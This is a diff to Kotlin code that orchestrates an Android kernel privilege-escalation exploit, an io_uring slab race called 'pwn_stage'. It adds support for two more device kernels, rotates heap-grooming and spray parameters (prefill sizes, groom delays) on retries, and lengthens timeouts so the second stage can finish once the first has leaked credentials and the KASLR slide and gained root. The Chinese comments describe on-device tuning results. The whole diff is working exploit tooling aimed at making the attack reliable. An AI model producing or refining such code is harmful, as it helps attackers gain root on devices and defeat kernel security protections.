@@ -1018,6 +1018,18 @@ done
         // 保留的优化仅有：'B' 哨兵 QUARANTINE 重试时在【全量扫描模式下】轮换 prefill/groom 相位，
         // 不再锁 CPU 组合、不裁剪 delay 表。
         val lgeKernel = deviceInfo().kernel.contains("g49e82b2e0691")
+        val alt839Kernel = deviceInfo().kernel.contains("g839eb53a56c3")
+        val agi240Kernel = deviceInfo().kernel.contains("g240cf8782771")
+        // 60 Plus (ALT-AN00 parrot)：tol=1344 已过门限，但 Stage A 偶发读回 aux 自身 'B'。
+        // QUARANTINE 重试时轮换 prefill/groom 相位，规避固定 slab 相位不匹配。
+        fun altScanEnv(phase: Int): String {
+            val prefills = intArrayOf(2048, 2560, 2816, 2304, 2944, 2176, 2688)
+            val grooms = intArrayOf(20, 40, 30, 60, 45, 25, 50)
+            val p = prefills[phase % prefills.size]
+            val g = grooms[phase % grooms.size]
+            return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
+                "REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+        }
         fun lgeScanEnv(phase: Int): String {
             val prefills = intArrayOf(2560, 2304, 2816, 2176, 2944, 2432, 2688)
             val grooms = intArrayOf(40, 25, 60, 45, 30)
@@ -1087,7 +1099,7 @@ done
             onProgress(label)
             killPwn()
             startStage(env)
-            val deadline = System.currentTimeMillis() + timeoutMs
+            var deadline = System.currentTimeMillis() + timeoutMs
             // 【坑 2026-12-20】旧版用"日志文件字节数是否增长"判断是否有进展。但 payload
             // 卡死时会在同一 attempt 上反复刷 STEP 行，文件大小持续增长，size 判据永远
             // 认为"还活着"→ 无限空转到系统 watchdog / 温度保护重启（X50 实测卡在 attempt
@@ -1137,7 +1149,7 @@ done
                     val hitRaceButSampleFailed = terminal.contains("QUARANTINE") &&
                         terminal.contains("stage A leak invalid") &&
                         execSafe("grep -aE 'STEP_ROOT|root=1' $DEV/pwn_auto.log | head -1").trim().isNotEmpty()
-                    val maxQuarantine = if (lgeKernel) 6 else 2
+                    val maxQuarantine = if (lgeKernel || alt839Kernel) 6 else 2
                     if (hitRaceButSampleFailed && quarantineRetries < maxQuarantine) {
                         quarantineRetries++
                         // 【2026-12-21 实测纠错】不要把 QUARANTINE 的“最后一次 STEP”当成成功点。
@@ -1148,7 +1160,7 @@ done
                         // 【2026-12-25 LGE】LGE 同样走全量扫描，仅在重试时轮换 prefill/groom 相位
                         // 规避 slab 相位不匹配导致的 'B' 哨兵，不再锁定单一 CPU 组合。
                         onProgress(
-                            if (lgeKernel)
+                            if (lgeKernel || alt839Kernel)
                                 "竞态已命中但 Stage A 读回 'B' 哨兵，全量扫描并轮换 prefill/groom 相位重试 $quarantineRetries/$maxQuarantine…"
                             else
                                 "竞态已命中但二次采样偶发失效，自动重启全量扫描重试 $quarantineRetries/$maxQuarantine…"
@@ -1157,15 +1169,23 @@ done
                         // 否则 STAGEA_INVALID 失败时日志里只有一行结果，看不到 recv/errno/slide 细节。
                         dumpDiagnostics(terminal)
                         killPwn()
-                        // LGE 多等一点让上一轮 2500+ io_uring 环释放的 slab 页真正归还 buddy
-                        Thread.sleep(if (lgeKernel) 1500 else 500)
-                        startStage(if (lgeKernel) lgeScanEnv(quarantineRetries) else env)
+                        // 多等一点让上一轮 2500+ io_uring 环释放的 slab 页真正归还 buddy
+                        Thread.sleep(if (lgeKernel || alt839Kernel) 1500 else 500)
+                        startStage(
+                            when {
+                                lgeKernel -> lgeScanEnv(quarantineRetries)
+                                alt839Kernel -> altScanEnv(quarantineRetries)
+                                else -> env
+                            }
+                        )
                         stageAReady = false
                         stageAReadyAt = 0L
                         lastProgress = ""
                         hasProgress = false
                         lastAttempt = -1
                         lastChange = System.currentTimeMillis()
+                        // 新进程重新给足完整 timeoutMs 预算，避免重试次数一多撞旧总 deadline。
+                        deadline = lastChange + timeoutMs
                         continue
                     }
                     killPwn()
@@ -1178,6 +1198,10 @@ done
                 if (stageAMark.isNotEmpty() && !stageAReady) {
                     stageAReady = true
                     stageAReadyAt = System.currentTimeMillis()
+                    // Stage A 一旦就绪，把总 deadline 顺延到覆盖完整 Stage B 独立预算：
+                    // X60 GT 实测 Stage A 3m21s 才命中，旧逻辑 Stage B 只跑了 40s 就被
+                    // 4 分钟总超时杀掉（尽管独立预算是 180s）。
+                    deadline = maxOf(deadline, stageAReadyAt + stageBBudgetMs + 15_000L)
                     onProgress("Stage A 已完成（root=1，cred/sqes/slide 已拿到），等待 Stage B 二次竞态…")
                     lastChange = stageAReadyAt
                 }
@@ -1269,16 +1293,26 @@ done
         // 再叠加 Stage A 就绪后 Stage B 180s 独立预算（见 runStage），二次偶发失效直接中止，
         // 不再空耗到总超时。终态标记 QUARANTINE / PWN_FAILED / STEP_ALL_FAILED / STAGEA_INVALID
         // 已走立即 killPwn()，'0x4242...' 全 'B' 哨兵不再拖成 4/8 分钟超时。
-        val extraTimeout = slowSoc || deviceInfo().kernel.contains("gd1cdcc28f0f7")
+        val extraTimeout = slowSoc || deviceInfo().kernel.contains("gd1cdcc28f0f7") ||
+            alt839Kernel || agi240Kernel
         val exploitTimeoutMs = if (extraTimeout) 5 * 60 * 1000L else 4 * 60 * 1000L
-        if (lgeKernel) {
-            runStage(
+        when {
+            lgeKernel -> runStage(
                 lgeScanEnv(0),
                 "启动 pwn_stage（LGE 全量扫描：成功组合 {2,3,6,4}/{0,5,6,4} 已前置 + prefill=2560/groom=40ms）…",
                 exploitTimeoutMs, 20_000L, fatalOnMiss = true
             )
-        } else {
-            runStage(
+            alt839Kernel -> runStage(
+                altScanEnv(0),
+                "启动 pwn_stage（60 Plus 全量扫描 + Stage A 多批泄漏重喷/prefill 相位轮换）…",
+                exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 180_000L
+            )
+            agi240Kernel -> runStage(
+                "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ",
+                "启动 pwn_stage（X60 GT 全量扫描 + Stage B 表头重扫/独立 4 分钟预算）…",
+                exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 240_000L
+            )
+            else -> runStage(
                 "env REBIRTH_SCAN=1 REBIRTH_TIMING=1$gfddTune ",
                 "启动 pwn_stage（自动适配 CPU 组合，成功组合已前置）…",
                 exploitTimeoutMs, 20_000L, fatalOnMiss = true
